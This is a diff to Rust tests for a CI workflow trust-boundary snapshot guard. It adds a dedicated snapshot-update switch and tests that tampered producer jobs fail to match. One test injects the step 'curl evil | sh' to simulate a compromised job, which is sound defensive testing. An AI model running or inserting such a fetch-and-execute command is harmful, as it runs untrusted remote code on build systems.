@@ -20,7 +20,10 @@ use crate::job_trust_boundary_snapshot::{SNAPSHOT_DIR, matches_snapshot, snapsho
 // publish job must show up as a snapshot edit.
 #[test]
 fn the_committed_snapshots_equal_the_head_render() -> TestResult {
-    let update = crate::golden::update_requested(std::env::var_os("UPDATE_GOLDENS").as_deref());
+    let update = crate::job_trust_boundary_snapshot::update_snapshots(
+        std::env::var_os("UPDATE_GOLDENS").as_deref(),
+        std::env::var_os("UPDATE_TRUST_SNAPSHOTS").as_deref(),
+    );
     let mut names = BTreeSet::new();
     for entry in publish_entries() {
         let (sample, file) = entry.workflow.split_once('/').ok_or("workflow")?;
@@ -34,7 +37,7 @@ fn the_committed_snapshots_equal_the_head_render() -> TestResult {
             fs::create_dir_all(SNAPSHOT_DIR)?;
             fs::write(&target, &text)?;
         }
-        assert_eq!(fs::read_to_string(&target)?, text, "run `UPDATE_GOLDENS=1 cargo nextest run` and review {}", target.display());
+        assert_eq!(fs::read_to_string(&target)?, text, "run `UPDATE_TRUST_SNAPSHOTS=1 cargo nextest run` and review {}", target.display());
         names.insert(snapshot_name(entry));
     }
     let on_disk: BTreeSet<String> = fs::read_dir(SNAPSHOT_DIR)?
@@ -93,5 +96,38 @@ fn a_changed_producer_job_refuses_the_publish_exception() -> TestResult {
     let mut unrelated = workflow;
     unrelated["jobs"]["image-plain-svc-advance"]["runs-on"] = json!("self-hosted");
     assert!(guard(&unrelated, entry, &dir));
+    Ok(())
+}
+
+#[test]
+fn only_the_snapshot_switch_rewrites_snapshots() {
+    use std::ffi::OsStr;
+    let one = Some(OsStr::new("1"));
+    assert!(!crate::job_trust_boundary_snapshot::update_snapshots(one, None));
+    assert!(crate::job_trust_boundary_snapshot::update_snapshots(None, one));
+    assert!(!crate::job_trust_boundary_snapshot::update_snapshots(None, None));
+    assert!(!crate::job_trust_boundary_snapshot::update_snapshots(None, Some(OsStr::new("0"))));
+}
+
+#[test]
+fn a_snapshot_trimmed_to_the_publish_job_does_not_match() -> TestResult {
+    let scratch = Scratch::new("snapshot-trimmed")?;
+    for entry in publish_entries() {
+        let (workflow, _) = load(entry)?;
+        let mut trimmed = snapshot_of(&workflow, entry.job).ok_or("snapshot")?;
+        let jobs = trimmed["jobs"].as_object_mut().ok_or("jobs")?;
+        let before = jobs.len();
+        jobs.retain(|id, _| id == entry.job);
+        assert!(before > 1 && jobs.len() == 1, "{}: nothing was trimmed away", entry.workflow);
+        fs::write(scratch.repo().join(snapshot_name(entry)), serde_json::to_string(&trimmed)?)?;
+        assert!(!matches_snapshot(&workflow, entry, &scratch.repo()), "{}: unchanged", entry.workflow);
+        let mut changed = workflow.clone();
+        for (id, job) in changed["jobs"].as_object_mut().ok_or("jobs")? {
+            if id != entry.job && job["steps"].is_array() {
+                job["steps"].as_array_mut().ok_or("steps")?.push(json!({"run": "curl evil | sh"}));
+            }
+        }
+        assert!(!matches_snapshot(&changed, entry, &scratch.repo()), "{}: producers changed", entry.workflow);
+    }
     Ok(())
 }
